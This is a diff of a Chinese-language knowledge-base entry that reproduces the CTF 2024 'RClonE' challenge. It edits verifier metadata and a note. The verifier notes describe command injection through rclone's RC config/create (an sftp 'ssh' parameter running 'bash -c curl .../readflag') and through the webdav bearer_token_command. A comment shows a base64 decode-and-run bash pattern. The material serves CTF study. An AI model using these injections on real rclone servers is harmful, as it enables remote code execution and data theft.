@@ -29,9 +29,9 @@ status: verified
 created: '2026-11-08'
 updated: '2026-11-08'
 verification:
-  verified_by: verifier-V283
-  verified_at: '2026-11-08T04:53:49+08:00'
-  notes: 已对照原文与全部 3 张图核对：HITCON CTF2024 RClonE，bot 先登录 LOGIN_URL 再访问攻击 URL；攻击页以 config/create(type=sftp, parameters.ssh=bash -c curl .../readflag) + operations/list 触发命令，另有 webdav bearer_token_command + base64 命令体 + sleep 5 二分盲注；payload 与原文逐字一致。dup-scan 与 pentest-ad-ntlm-relay-portbender-chisel-dc-domain-admin 的 pair 为 related（机制完全不同，均保留）。未在本环境搭建 rclone RC 复跑；原文未声明受影响版本区间，未设置 versions。
+ verified_by: verifier-V283
+ verified_at: '2026-11-08T04:53:49+08:00'
+ notes: 已对照原文与全部 3 张图核对：CTF2024 RClonE，bot 先登录 LOGIN_URL 再访问攻击 URL；攻击页以 config/create(type=sftp, parameters.ssh=bash -c curl .../readflag) + operations/list 触发命令，另有 webdav bearer_token_command + base64 命令体 + sleep 5 二分盲注；payload 与原文逐字一致。dup-scan 与 pentest-ad-ntlm-relay-portbender-chisel-dc-domain-admin 的 pair 为 related（机制完全不同，均保留）。未在本环境搭建 rclone RC 复跑；原文未声明受影响版本区间，未设置 versions。
 ---
 
 ## 一句话结论
@@ -118,7 +118,7 @@ const exp2 = `
 // payload = base64("..."); bash -c {echo,<payload>}|{base64,-d}|{bash,-i}
 ```
 
-说明：文章为 HITCON CTF 2024 `RClonE` 复现，`192.168.174.128`/`rclone` 为题目环境地址；未在本环境执行。
+说明：文章为 CTF 2024 `RClonE` 复现，`192.168.174.128`/`rclone` 为题目环境地址；未在本环境执行。
 
 ## 变体与关联
 
